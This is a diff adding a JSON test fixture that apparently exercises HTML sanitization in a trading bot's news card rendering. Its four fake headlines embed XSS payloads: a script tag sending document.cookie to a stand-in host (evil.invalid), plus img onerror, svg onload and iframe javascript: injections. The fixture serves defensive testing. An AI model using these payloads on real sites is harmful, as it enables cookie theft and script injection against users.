@@ -1,0 +1,49 @@
+{
+  "_fixture": {
+    "category": "news",
+    "name": "html-script-headline",
+    "target_feature": "HTML Sanitization & XSS Prevention (src/cortex/cards.ts:365, src/web/pill.ts)",
+    "channel": "Alpaca News Stream",
+    "threat_model": "Malicious news headlines containing embedded HTML elements, JavaScript execution triggers, SVG onload events, and iframe injections targeting Discord embeds and Web UI rendering",
+    "expected_handling": "Audit F-A4-02 escaping (src/cortex/cards.ts:365) sanitizes Markdown/HTML before rendering cards; cleanText (AlpacaClient.ts:188) strips or escapes tags; web frontend prevents script execution in DOM",
+    "shape_citation": "NewsRow at src/broker/AlpacaClient.ts:177-185, card clean/escaping at src/cortex/cards.ts:365-375"
+  },
+  "news": [
+    {
+      "id": 917001,
+      "headline": "ACME Robotics <script>fetch('https://evil.invalid/steal?c='+document.cookie)</script> declares quarterly profit",
+      "summary": "Headline embeds direct script tag execution attempt targeting browser execution context.",
+      "symbols": ["ACME"],
+      "source": "Malicious Wire Syndication",
+      "created_at": "2026-10-30T14:10:00Z",
+      "url": "https://example.invalid/xss/script"
+    },
+    {
+      "id": 917002,
+      "headline": "Solaris Motors <img src=\"x\" onerror=\"alert('XSS_INJECTION')\"> secures municipal fleet financing",
+      "summary": "Headline embeds inline image tag with onerror event handler to trigger on broken image render.",
+      "symbols": ["SOLR"],
+      "source": "Malicious Wire Syndication",
+      "created_at": "2026-10-30T14:15:00Z",
+      "url": "https://example.invalid/xss/img"
+    },
+    {
+      "id": 917003,
+      "headline": "Zeppelin Systems <svg/onload=alert(document.domain)> closes $50M credit line",
+      "summary": "Headline embeds SVG vector onload execution payload designed to bypass naive tag filters.",
+      "symbols": ["ZEPH"],
+      "source": "Malicious Wire Syndication",
+      "created_at": "2026-10-30T14:20:00Z",
+      "url": "https://example.invalid/xss/svg"
+    },
+    {
+      "id": 917004,
+      "headline": "CloudNine <iframe src=\"javascript:alert('IFRAME_EXEC')\"></iframe> expanding data center regions",
+      "summary": "Headline embeds iframe pointing to javascript pseudo-protocol URL.",
+      "symbols": ["CLOD"],
+      "source": "Malicious Wire Syndication",
+      "created_at": "2026-10-30T14:25:00Z",
+      "url": "https://example.invalid/xss/iframe"
+    }
+  ]
+}
